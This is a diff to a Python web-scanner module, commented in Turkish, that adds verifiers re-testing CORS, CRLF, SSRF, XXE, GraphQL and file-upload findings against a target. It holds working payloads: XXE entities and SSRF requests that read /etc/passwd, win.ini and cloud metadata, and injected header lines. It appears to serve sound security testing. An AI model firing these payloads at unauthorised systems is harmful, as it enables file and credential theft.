@@ -11,7 +11,15 @@ kanıt yöntemiyle yeniden üretir:
   * kanıt, gönderilen payload'dan türetilemeyen bir sinyaldir: rastgele büyük
     sayıların ÇARPIMI (CMDi/SSTI), dosya imzası + olmayan dosya kontrolü (LFI),
     hata aç/kapa + doğru/yanlış koşul farkı (SQLi), çalışan JS / kaçışsız etiket
-    (XSS), yönlendirme hedefi (open redirect).
+    (XSS), yönlendirme hedefi (open redirect), rastgele kötü kökenin ACAO'da
+    yansıması (CORS), rastgele ADLI başlığın yanıtta ayrı başlık olması (CRLF),
+    dosya/meta-veri imzası + olmayan kaynak kontrolü (SSRF bant-içi, XXE), JSON'da
+    yürütülmüş sorgu sonucu (GraphQL), yüklenen dosyanın kaynak değil ÇIKTI sunması
+    (dosya yükleme).
+
+Bilerek doğrulanmayanlar: JWT (bulgu belirteci taşımaz — gizlilik), IDOR (iki ayrı
+hesap gerekir), HTTP smuggling ve race (yeniden denemesi başka kullanıcıları ya da
+veriyi etkileyebilir), OAST/kör türler (``oast`` doğrulaması kendi kanıtıdır).
 
 Hüküm: CONFIRMED (bağımsız kanıt tuttu) · REFUTED (yansıtıcı türde kesin olumsuz)
 · INCONCLUSIVE (bu yöntemle gözlenemez — kör/zaman tabanlı, ulaşılamadı, bütçe).
@@ -27,6 +35,7 @@ from __future__ import annotations
 
 import difflib
 import html
+import json
 import logging
 import random
 import re
@@ -252,6 +261,25 @@ class Requester:
             return None
         return self._wrap("resource", r, f"curl -sk -D - {shlex.quote(url)}")
 
+    def request(self, method: str, url: str, *, headers: Optional[Dict[str, str]] = None,
+                data: Any = None, json_body: Any = None, follow_redirects: bool = False,
+                variant: str = "raw", session: Any = None) -> Optional[Sent]:
+        """Tek ham istek: özel başlık (Origin, Content-Type) ya da ham gövde (XML,
+        GraphQL). Bütçe + kapsam koruması ``send``/``fetch`` ile aynı; ``session``
+        verilirse (kimliksiz oturum) o kullanılır."""
+        self._guard(url)
+        kw: Dict[str, Any] = {}
+        if headers:
+            kw["headers"] = headers
+        if data is not None:
+            kw["data"] = data
+        if json_body is not None:
+            kw["json"] = json_body
+        r = self._call(method, url, follow_redirects=follow_redirects, session=session, **kw)
+        if r is None:
+            return None
+        return self._wrap(variant, r, _curl(method, url, headers, data, json_body))
+
     def send(self, point: InjectionPoint, value: Any,
              follow_redirects: bool = True) -> List[Sent]:
         data: Dict[str, Any] = dict(point.params)
@@ -278,10 +306,11 @@ class Requester:
             out.append(self._wrap(variant, r, poc))
         return out
 
-    def _call(self, method: str, url: str, follow_redirects: bool, **kw: Any) -> Any:
+    def _call(self, method: str, url: str, follow_redirects: bool,
+              session: Any = None, **kw: Any) -> Any:
         try:
-            return self.session.request(method, url, timeout=self.TIMEOUT,
-                                        allow_redirects=follow_redirects, **kw)
+            return (session or self.session).request(method, url, timeout=self.TIMEOUT,
+                                                     allow_redirects=follow_redirects, **kw)
         except Exception as exc:  # noqa: BLE001 — ağ hatası doğrulamayı düşürmez
             _logger.debug("[ActiveVerify] %s %s failed: %r", method, url, exc)
             return None
@@ -299,9 +328,32 @@ class Requester:
         return Sent(variant, int(getattr(r, "status_code", 0) or 0), text, headers, poc)
 
 
-def _json_dumps(d: Dict[str, Any]) -> str:
-    import json
+def _json_dumps(d: Any) -> str:
     return json.dumps(d, ensure_ascii=False)
+
+
+def _curl(method: str, url: str, headers: Optional[Dict[str, str]] = None,
+          data: Any = None, json_body: Any = None) -> str:
+    """Ham isteğin elle tekrarlanabilir curl karşılığı (rapor PoC'si)."""
+    parts = ["curl", "-sk", "-D", "-"]
+    if method != "GET":
+        parts += ["-X", method]
+    parts.append(shlex.quote(url))
+    hdrs = dict(headers or {})
+    if json_body is not None:
+        hdrs.setdefault("Content-Type", "application/json")
+    parts += ["-H " + shlex.quote(f"{k}: {v}") for k, v in hdrs.items() if v is not None]
+    if json_body is not None:
+        body = _json_dumps(json_body)
+    elif isinstance(data, bytes):
+        body = data.decode("utf-8", "replace")
+    elif isinstance(data, dict):
+        body = urlencode(data)
+    else:
+        body = "" if data is None else str(data)
+    if body:
+        parts += ["--data-binary", shlex.quote(body)]
+    return " ".join(parts)
 
 
 def _token(n: int = 8) -> str:
@@ -470,9 +522,21 @@ class SSTIVerifier(_ProductOracleVerifier):
                 f"[[${{{e}}}]]", f"{{{e}}}", f"@({e})", f"{{{{={e}}}}}"]
 
 
+_FILE_SIGS = (re.compile(r"root:[x*!]?:0:0:"),
+              re.compile(r"\[(fonts|extensions|mci extensions)\]", re.I))
+
+
+def _file_sig(text: str) -> Optional[str]:
+    """/etc/passwd ya da win.ini içerik imzası (LFI, SSRF file://, XXE ortak kanıtı)."""
+    for sig in _FILE_SIGS:
+        m = sig.search(text or "")
+        if m:
+            return m.group(0)
+    return None
+
+
 class LFIVerifier(Verifier):
     name = "lfi"
-    _SIGS = (re.compile(r"root:[x*!]?:0:0:"), re.compile(r"\[(fonts|extensions|mci extensions)\]", re.I))
 
     def handles(self, vtype: str) -> bool:
         return any(k in vtype for k in ("lfi", "traversal", "file inclusion", "path traversal"))
@@ -485,12 +549,9 @@ class LFIVerifier(Verifier):
     def replay_signal(self, finding: Dict[str, Any], base: Optional[Sent], s: Sent) -> bool:
         return bool(self._hit(s.text)) and (base is None or not self._hit(base.text))
 
-    def _hit(self, text: str) -> Optional[str]:
-        for sig in self._SIGS:
-            m = sig.search(text or "")
-            if m:
-                return m.group(0)
-        return None
+    @staticmethod
+    def _hit(text: str) -> Optional[str]:
+        return _file_sig(text)
 
     def verify(self, point: InjectionPoint, finding: Dict[str, Any],
                req: Requester) -> VerificationResult:
@@ -956,6 +1017,455 @@ class SecurityHeaderVerifier(_ResourceVerifier):
                                   f"yeniden çekilen yanıtta {header} {state} (HTTP {s.status})", s.poc)
 
 
+# --- Başlık / protokol türleri: CORS, CRLF, SSRF, XXE, GraphQL, dosya yükleme -------
+
+def _evidence_dict(finding: Dict[str, Any]) -> Dict[str, Any]:
+    ev = finding.get("evidence")
+    return ev if isinstance(ev, dict) else {}
+
+
+# Engel/hız sınırı/sunucu hatası: yanıt açığın yokluğunu göstermez → çürütme yapılmaz.
+_UNRELIABLE = frozenset({401, 403, 407, 429})
+
+
+def _unreliable(s: Sent) -> bool:
+    return s.status in _UNRELIABLE or s.status >= 500 or s.status == 0
+
+
+class CORSVerifier(_ResourceVerifier):
+    """Kanıt: uç, tarayıcının HİÇ kullanmadığı rastgele bir kötü köken (ya da ``null``
+    / hedefin sahte alt alanı / sonek hilesi) ile yeniden istenir; ACAO o kökeni aynen
+    geri veriyorsa açık gerçektir. Bulgu kimlikli okuma (credentials/ATO) iddia ediyorsa
+    ``Access-Control-Allow-Credentials: true`` da aranır — yoksa iddia çürür."""
+    name = "cors"
+    _CREDS = re.compile(r"credential|\bato\b")
+
+    def handles(self, vtype: str) -> bool:
+        return "cors" in vtype and "chain" not in vtype and "xss" not in vtype
+
+    def _subject(self, finding: Dict[str, Any]) -> str:
+        vt = _vtype(finding)
+        if "preflight" in vt:
+            return "preflight"
+        if "null" in vt:
+            return "null"
+        if "subdomain" in vt or "suffix" in vt:
+            return "subdomain"
+        return "wildcard" if "wildcard" in vt else "reflect"
+
+    @staticmethod
+    def _origins(mode: str, host: str, tok: str) -> List[str]:
+        if mode == "null":
+            return ["null"]
+        if mode == "subdomain":       # sahte alt alan + saldırganın alabileceği sonek/önek
+            return [f"https://wsv{tok}.{host}", f"https://{host}.wsv{tok}.example.com",
+                    f"https://wsv{tok}{host}"]
+        return [f"https://wsv{tok}.example.com"]
+
+    @staticmethod
+    def _acl(s: Sent) -> Tuple[str, bool]:
+        acao = s.headers.get("access-control-allow-origin", "").strip()
+        acac = s.headers.get("access-control-allow-credentials", "").strip().lower() == "true"
+        return acao, acac
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        mode = point.param
+        tok = _token()
+        claims_creds = bool(self._CREDS.search(_vtype(finding)))
+        if mode == "preflight":
+            return self._preflight(point, req, tok)
+        last: Optional[Sent] = None
+        for origin in self._origins(mode, (urlparse(point.url).hostname or "").lower(), tok):
+            s = req.request("GET", point.url, headers={"Origin": origin}, variant="cors")
+            if s is None:
+                continue
+            last = s
+            acao, acac = self._acl(s)
+            if mode == "wildcard" and acao == "*":
+                return VerificationResult(
+                    Verdict.CONFIRMED, "cors:wildcard",
+                    f"rastgele köken {origin} için ACAO: *"
+                    + ("; ACAC: true (tarayıcı * ile kimlikli okumaya izin vermez)" if acac else ""),
+                    s.poc)
+            if acao.lower() != origin.lower():
+                continue
+            if claims_creds and not acac:
+                return VerificationResult(
+                    Verdict.REFUTED, self.name,
+                    f"köken {origin} yansıyor ama Access-Control-Allow-Credentials: true yok — "
+                    "kimlikli yanıt okunamaz, etki iddia edilenden düşük", s.poc)
+            return VerificationResult(
+                Verdict.CONFIRMED, f"cors:{mode}_reflected",
+                f"Origin: {origin} → ACAO: {acao}" + ("; ACAC: true" if acac else "")
+                + f" (HTTP {s.status})", s.poc)
+        if last is None:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        if _unreliable(last):
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                      f"HTTP {last.status} (engel/yetki/sunucu hatası)")
+        return VerificationResult(Verdict.REFUTED, self.name,
+                                  "rastgele kötü köken(ler) ACAO başlığında kabul edilmedi "
+                                  f"(ACAO: {self._acl(last)[0] or 'yok'})")
+
+    def _preflight(self, point: InjectionPoint, req: Requester, tok: str) -> VerificationResult:
+        origin = f"https://wsv{tok}.example.com"
+        s = req.request("OPTIONS", point.url, variant="cors-preflight", headers={
+            "Origin": origin, "Access-Control-Request-Method": "PUT",
+            "Access-Control-Request-Headers": "authorization"})
+        if s is None:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        acao, acac = self._acl(s)
+        acah = s.headers.get("access-control-allow-headers", "").lower()
+        origin_ok = acao.lower() == origin or (acao == "*" and not acac)
+        if origin_ok and ("authorization" in acah or acah.strip() == "*"):
+            return VerificationResult(
+                Verdict.CONFIRMED, "cors:preflight",
+                f"ön-uçuş: Origin {origin} → ACAO: {acao}, ACAH: {acah[:80]}"
+                + ("; ACAC: true" if acac else ""), s.poc)
+        if _unreliable(s):
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, f"ön-uçuş HTTP {s.status}")
+        return VerificationResult(Verdict.REFUTED, self.name,
+                                  "ön-uçuş rastgele kökene Authorization başlığıyla izin vermedi "
+                                  f"(ACAO: {acao or 'yok'}, ACAH: {acah[:80] or 'yok'})")
+
+
+class CRLFVerifier(Verifier):
+    """Kanıt: RASTGELE adlı bir başlık (``X-Wsv-<tok>``) satır sonuyla enjekte edilir;
+    yanıtta o AD ayrı bir başlık olarak belirirse yanıt gerçekten bölünmüştür. Değerin
+    başka bir başlığın (Location) İÇİNDE yansıması kanıt sayılmaz."""
+    name = "crlf"
+    _SEQS = ("\r\n", "\n", "\r", "%0d%0a", "\u560d\u560a")
+
+    def handles(self, vtype: str) -> bool:
+        return (("crlf" in vtype or "response splitting" in vtype)
+                and not any(k in vtype for k in ("smtp", "email", "log poisoning")))
+
+    def locate(self, finding: Dict[str, Any], resolver: "InjectionPointResolver",
+               target: str) -> Optional[InjectionPoint]:
+        ev = _evidence_dict(finding)
+        url = str(finding.get("url") or "")
+        hdr = str(ev.get("injected_header") or ev.get("header") or "")
+        if hdr and url.startswith(("http://", "https://")):
+            return InjectionPoint(url, "GET", "header", hdr, variants=())
+        param = str(ev.get("param") or "")
+        if param and not (finding.get("param") or finding.get("parameter")):
+            finding = dict(finding, param=param)
+        return resolver.resolve(finding)
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        seen = str(_evidence_dict(finding).get("seq") or "")
+        name, val = f"X-Wsv-{_token(6)}", _token(10)
+        reached = False
+        for seq in dict.fromkeys(([seen] if seen else []) + list(self._SEQS)):
+            line = f"{seq}{name}: {val}"
+            if point.location == "header":
+                one = req.request("GET", point.url, headers={point.param: f"https://example.com/{line}"},
+                                  variant="header")
+                sent = [one] if one is not None else []
+            else:
+                sent = req.send(point, f"{point.base_value}{line}", follow_redirects=False)
+            for s in sent:
+                reached = True
+                if name.lower() in s.headers:
+                    return VerificationResult(
+                        Verdict.CONFIRMED, "crlf:injected_header",
+                        f"enjekte edilen '{name}: {val}' yanıtta AYRI başlık olarak döndü "
+                        f"({s.variant}, HTTP {s.status}); dizi: {seq!r}", s.poc)
+        if not reached:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        return VerificationResult(Verdict.REFUTED, self.name,
+                                  "hiçbir satır sonu dizisi yanıtta yeni bir başlık oluşturmadı")
+
+
+_META_SIG = re.compile(r"\b(?:ami-id|instance-id|local-ipv4|security-credentials|droplet_id|"
+                       r"instance-type)\b")
+
+
+class SSRFVerifier(Verifier):
+    """Kanıt (yalnız bant-içi): sunucu verilen adresi KENDİSİ çekip içeriği yanıta koyar —
+    ``file://`` → /etc/passwd (win.ini) imzası, bulut meta-veri adresi → meta-veri
+    anahtarları; olmayan kaynak kontrolü statik içeriği eler. Port/zaman/kör bulgular
+    yanıtta içerik taşımadığından çürütülmez (INCONCLUSIVE)."""
+    name = "ssrf"
+    _FILE = ("file:///etc/passwd", "file:///c:/windows/win.ini")
+    _META = ("http://169.254.169.254/latest/meta-data/", "http://169.254.169.254/metadata/v1/")
+
+    def handles(self, vtype: str) -> bool:
+        return "ssrf" in vtype and not any(
+            k in vtype for k in ("oast", "callback", "dns", "redirect", "jwt", "oauth", "esi ",
+                                 "→", "->", "risk", "ssrf/xxe"))
+
+    @staticmethod
+    def _hit(text: str) -> Optional[str]:
+        sig = _file_sig(text)
+        if sig:
+            return sig
+        m = _META_SIG.search(text or "")
+        return m.group(0) if m else None
+
+    def replay_signal(self, finding: Dict[str, Any], base: Optional[Sent], s: Sent) -> bool:
+        return bool(self._hit(s.text)) and (base is None or not self._hit(base.text))
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        vt = _vtype(finding)
+        base = _by_variant(req.send(point, point.base_value))
+        if not base:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        if "metadata" in vt:
+            payloads: Tuple[str, ...] = self._META
+        elif "file" in vt or "scheme" in vt:
+            payloads = self._FILE
+        else:
+            payloads = self._FILE + self._META
+        tok = _token()
+        for payload in payloads:
+            for s in req.send(point, payload):
+                sig = self._hit(s.text)
+                b = base.get(s.variant)
+                if not sig or (b is not None and self._hit(b.text)):
+                    continue
+                ctl = (f"file:///etc/wsnx_{tok}" if payload.startswith("file:")
+                       else f"http://wsv{tok}.invalid/latest/meta-data/")
+                if any(self._hit(c.text) for c in req.send(point, ctl) if c.variant == s.variant):
+                    return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                              "imza olmayan kaynakta da görünüyor (statik içerik)")
+                kind = "file_read" if payload.startswith("file:") else "cloud_metadata"
+                return VerificationResult(
+                    Verdict.CONFIRMED, f"ssrf:{kind}",
+                    f"sunucu {payload} içeriğini yanıta koydu: imza '{sig}' ({s.variant}); "
+                    "olmayan kaynak kontrolü temiz", s.poc)
+        in_band = any(k in vt for k in ("metadata", "scheme", "file://"))
+        if in_band and not _is_blind(finding):
+            return VerificationResult(Verdict.REFUTED, self.name,
+                                      "sunucu ne dosya ne bulut meta-veri içeriğini yanıta koydu")
+        return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                  "port/zaman/kör tabanlı SSRF — yanıtta içerik yok, bant-içi "
+                                  "kanıt alınamaz")
+
+
+class XXEVerifier(_ResourceVerifier):
+    """Kanıt: uca dış varlıklı XML gönderilir; yanıtta /etc/passwd (win.ini) imzası çıkar,
+    düz XML'de ve OLMAYAN dosyaya işaret eden varlıkta çıkmazsa ayrıştırıcı dış varlığı
+    çözmüştür. Uç başka kök eleman/şema bekleyebilir → kanıt alınamazsa çürütülmez.
+    DoS (varlık patlaması), kör/OOB, SVG yükleme ve SAML türleri denenmez."""
+    name = "xxe"
+    _CTYPES = ("application/xml", "text/xml")
+
+    def handles(self, vtype: str) -> bool:
+        return "xxe" in vtype and not any(
+            k in vtype for k in ("expansion", "dos risk", "oob", "callback", "blind", "svg", "saml"))
+
+    @staticmethod
+    def _doc(system_id: str) -> str:
+        return ('<?xml version="1.0"?><!DOCTYPE root [<!ENTITY wsv SYSTEM '
+                f'"{system_id}">]><root><data>&wsv;</data></root>')
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        tok = _token()
+
+        def post(xml: str, ct: str) -> Optional[Sent]:
+            return req.request("POST", point.url, headers={"Content-Type": ct},
+                               data=xml.encode("utf-8"), variant=ct)
+
+        reached = False
+        for ct in self._CTYPES:
+            base = post(f'<?xml version="1.0"?><root><data>wsv{tok}</data></root>', ct)
+            if base is None:
+                continue
+            reached = True
+            if _file_sig(base.text):
+                continue                                  # imza zaten sayfada: kanıt olamaz
+            for path in ("file:///etc/passwd", "file:///c:/windows/win.ini"):
+                s = post(self._doc(path), ct)
+                sig = _file_sig(s.text) if s is not None else None
+                if s is None or not sig:
+                    continue
+                ctl = post(self._doc(f"file:///etc/wsnx_{tok}"), ct)
+                if ctl is not None and _file_sig(ctl.text):
+                    return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                              "imza olmayan dosyada da görünüyor (statik içerik)")
+                return VerificationResult(
+                    Verdict.CONFIRMED, "xxe:file_read",
+                    f"dış varlık {path} çözüldü: imza '{sig}' ({ct}); düz XML ve olmayan "
+                    "dosya kontrolü temiz", s.poc)
+        if not reached:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                  "genel XML yapısıyla dosya içeriği yanıta yansımadı (uç farklı "
+                                  "kök eleman/şema bekliyor olabilir) — çürütülmez")
+
+
+_AUTH_HEADERS = frozenset({"authorization", "cookie", "x-api-key", "x-auth-token",
+                           "x-access-token", "proxy-authorization"})
+
+
+def _anonymous_session(session: Any) -> Any:
+    """Kimlik bilgisi taşımayan oturum ("kimliksiz erişim" iddiası kimlikle doğrulanmasın).
+    Oturum zaten kimliksizse kendisi; değilse çıkış ayarları (proxy/TLS) aynı, kimlik
+    başlıkları ve çerezleri OLMAYAN yeni bir requests oturumu. Paylaşılan oturum asla
+    değiştirilmez (eşzamanlı fazların kimliği düşmez)."""
+    headers = dict(getattr(session, "headers", None) or {})
+    jar = getattr(session, "cookies", None)
+    try:
+        has_cookies = jar is not None and len(jar) > 0
+    except TypeError:
+        has_cookies = False
+    if not (has_cookies or getattr(session, "auth", None) is not None
+            or any(str(k).lower() in _AUTH_HEADERS for k in headers)):
+        return session
+    import requests
+    anon = requests.Session()
+    anon.headers.update({k: v for k, v in headers.items() if str(k).lower() not in _AUTH_HEADERS})
+    anon.proxies.update(dict(getattr(session, "proxies", None) or {}))
+    anon.verify = getattr(session, "verify", True)
+    return anon
+
+
+def _gql_value(s: Optional[Sent], *path: str) -> str:
+    """Yürütülmüş GraphQL sonucu: JSON ``data.<path>`` dize değeri ("" = yok). Gövdede
+    ``"data"`` / ``__typename`` METNİNİN geçmesi (SPA, hata sayfası) sayılmaz."""
+    if s is None or not 200 <= s.status < 300:
+        return ""
+    try:
+        cur: Any = json.loads(s.text or "")
+    except ValueError:
+        return ""
+    if isinstance(cur, list):
+        cur = cur[0] if cur else {}
+    for key in ("data", *path):
+        cur = cur.get(key) if isinstance(cur, dict) else None
+    return cur if isinstance(cur, str) else ""
+
+
+class GraphQLVerifier(_ResourceVerifier):
+    """Kanıt: yanıt JSON olarak ayrıştırılır, yürütülmüş sorgu sonucu aranır.
+      * introspection (kimliksiz): kimlik taşımayan oturumla ``__schema`` sorgusu —
+        yalnız ``__typename`` yanıtlanıyorsa introspection kapalıdır (iddia çürür);
+      * CSRF: tarayıcının ön-uçuşsuz gönderebildiği form-encoded / text/plain gövdeyle
+        sorgu yürütülüyor mu."""
+    name = "graphql"
+    _MODES = {"csrf_form": ("application/x-www-form-urlencoded", "query=%7B__typename%7D"),
+              "csrf_text": ("text/plain", '{"query":"{ __typename }"}')}
+
+    @staticmethod
+    def _mode(vtype: str) -> Optional[str]:
+        if "graphql" not in vtype:
+            return None
+        if "introspection" in vtype:
+            return "introspection"
+        if "csrf" in vtype:
+            return "csrf_text" if "text/plain" in vtype else "csrf_form" if "form" in vtype else None
+        return None
+
+    def handles(self, vtype: str) -> bool:
+        return self._mode(vtype) is not None
+
+    def _subject(self, finding: Dict[str, Any]) -> str:
+        return self._mode(_vtype(finding)) or self.name
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        if point.param == "introspection":
+            return self._introspection(point, req)
+        ctype, body = self._MODES[point.param]
+        s = req.request("POST", point.url, headers={"Content-Type": ctype}, data=body,
+                        variant=ctype)
+        if s is None:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        name = _gql_value(s, "__typename")
+        if name:
+            return VerificationResult(
+                Verdict.CONFIRMED, f"graphql:{point.param}",
+                f"{ctype} gövdeli sorgu yürütüldü (data.__typename={name}) — tarayıcı bu "
+                "isteği CORS ön-uçuşu olmadan başka siteden gönderebilir", s.poc)
+        if _unreliable(s):
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, f"HTTP {s.status}")
+        return VerificationResult(Verdict.REFUTED, self.name,
+                                  f"{ctype} gövdeli sorgu yürütülmedi (yanıtta data.__typename "
+                                  f"yok, HTTP {s.status})")
+
+    def _introspection(self, point: InjectionPoint, req: Requester) -> VerificationResult:
+        anon = _anonymous_session(req.session)
+        try:
+            s = req.request("POST", point.url, json_body={"query": "{ __schema { queryType { name } } }"},
+                            variant="json", session=anon)
+        finally:
+            if anon is not req.session:
+                anon.close()
+        if s is None:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        name = _gql_value(s, "__schema", "queryType", "name")
+        if name:
+            return VerificationResult(
+                Verdict.CONFIRMED, "graphql:introspection",
+                f"kimlik bilgisi olmadan __schema sorgusu yürütüldü (queryType={name})", s.poc)
+        if s.status == 429 or s.status >= 500 or s.status == 0:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, f"HTTP {s.status}")
+        return VerificationResult(Verdict.REFUTED, self.name,
+                                  f"kimliksiz __schema sorgusu yürütülmedi (HTTP {s.status}) — "
+                                  "introspection kapalı ya da kimlik istiyor")
+
+
+class FileUploadVerifier(_ResourceVerifier):
+    """Kanıt: tarayıcının yüklediği dosyanın adresi YENİDEN çekilir (yeniden yükleme
+    yapılmaz — hedefe yeni dosya bırakılmaz).
+      * çalıştırma: işaret yanıtta VAR ve kaynak kod (``<?php`` / ``<%``) YOK → sunucu
+        kodu çalıştırdı; kaynak düz metin geliyorsa kod çalışmıyor (iddia çürür);
+      * xss: dosya satır-içi HTML/SVG olarak sunuluyor (attachment değil)."""
+    name = "file_upload"
+    _SOURCE = ("<?php", "<?=", "<%")
+
+    def handles(self, vtype: str) -> bool:
+        return "unrestricted file upload" in vtype
+
+    def locate(self, finding: Dict[str, Any], resolver: "InjectionPointResolver",
+               target: str) -> Optional[InjectionPoint]:
+        ev = _evidence_dict(finding)
+        url = str(ev.get("uploaded_url") or "")
+        marker = str(ev.get("execution_marker") or "")
+        if not url.startswith(("http://", "https://")) or not marker:
+            return None
+        return InjectionPoint(url, "GET", "resource", marker, variants=())
+
+    def verify(self, point: InjectionPoint, finding: Dict[str, Any],
+               req: Requester) -> VerificationResult:
+        s = req.fetch(point.url)
+        if s is None:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name, "hedefe ulaşılamadı")
+        if s.status != 200:
+            return VerificationResult(Verdict.INCONCLUSIVE, self.name,
+                                      f"yüklenen dosya HTTP {s.status} (sunucu silmiş olabilir) — "
+                                      "elle doğrulanmalı")
+        body, marker = s.text or "", point.param
+        is_xss = str(finding.get("check") or "") == "xss"
+        if not is_xss and any(o in body.lower() for o in self._SOURCE):
+            return VerificationResult(Verdict.REFUTED, self.name,
+                                      "dosyanın kaynak kodu düz metin sunuluyor — sunucu kodu "
+                                      "ÇALIŞTIRMIYOR")
+        if marker not in body:
+            return VerificationResult(Verdict.REFUTED, self.name,
+                                      "adres artık yüklenen içeriği (işareti) sunmuyor")
+        if is_xss:
+            ct = s.headers.get("content-type", "").lower()
+            attach = "attachment" in s.headers.get("content-disposition", "").lower()
+            if ("html" in ct or "svg" in ct) and not attach:
+                return VerificationResult(
+                    Verdict.CONFIRMED, "upload:inline_active_content",
+                    f"yüklenen dosya {ct.split(';')[0]} olarak satır-içi sunuluyor; betik "
+                    f"işareti '{marker}' gövdede", s.poc)
+            return VerificationResult(Verdict.REFUTED, self.name,
+                                      f"dosya {ct.split(';')[0] or 'türsüz'}"
+                                      + (" ek (attachment)" if attach else "")
+                                      + " olarak sunuluyor — tarayıcıda betik çalışmaz")
+        return VerificationResult(Verdict.CONFIRMED, "upload:code_executed",
+                                  f"işaret '{marker}' yanıtta, kaynak kod yok — sunucu yüklenen "
+                                  "kodu çalıştırdı", s.poc)
+
+
 # ---------------------------------------------------------------------------
 # Tarayıcı (XSS yürütme kanıtı) — isteğe bağlı, tembel, tek örnek
 # ---------------------------------------------------------------------------
@@ -1094,8 +1604,11 @@ class ActiveVerificationEngine:
         self.screenshot_dir = screenshot_dir
         self.max_screenshots = max(0, int(max_screenshots))
         self.screenshot_budget = max(5.0, float(screenshot_budget))
-        # Sıra önemli: özel olan genelden önce (NoSQL ⊄ SQL, clickjacking ⊄ başlık).
+        # Sıra önemli: özel olan genelden önce (NoSQL ⊄ SQL, clickjacking ⊄ başlık,
+        # "SSRF … (LFI via file://)" LFI değil, "Response Splitting → XSS" XSS değil).
         self.verifiers: List[Verifier] = [
+            SSRFVerifier(), XXEVerifier(), CRLFVerifier(), CORSVerifier(), GraphQLVerifier(),
+            FileUploadVerifier(),
             NoSQLiVerifier(), SQLiVerifier(), XSSVerifier(self._browser),
             CommandInjectionVerifier(), SSTIVerifier(), LFIVerifier(), OpenRedirectVerifier(),
             SensitiveFileVerifier(), ClickjackingVerifier(self._browser), SecurityHeaderVerifier(),
@@ -1288,6 +1801,8 @@ __all__ = [
     "Requester", "Verifier", "SQLiVerifier", "XSSVerifier", "CommandInjectionVerifier",
     "SSTIVerifier", "LFIVerifier", "OpenRedirectVerifier", "NoSQLiVerifier",
     "SensitiveFileVerifier", "ClickjackingVerifier", "SecurityHeaderVerifier",
+    "CORSVerifier", "CRLFVerifier", "SSRFVerifier", "XXEVerifier", "GraphQLVerifier",
+    "FileUploadVerifier",
     "ActiveVerificationEngine",
     "run_active_verification",
 ]
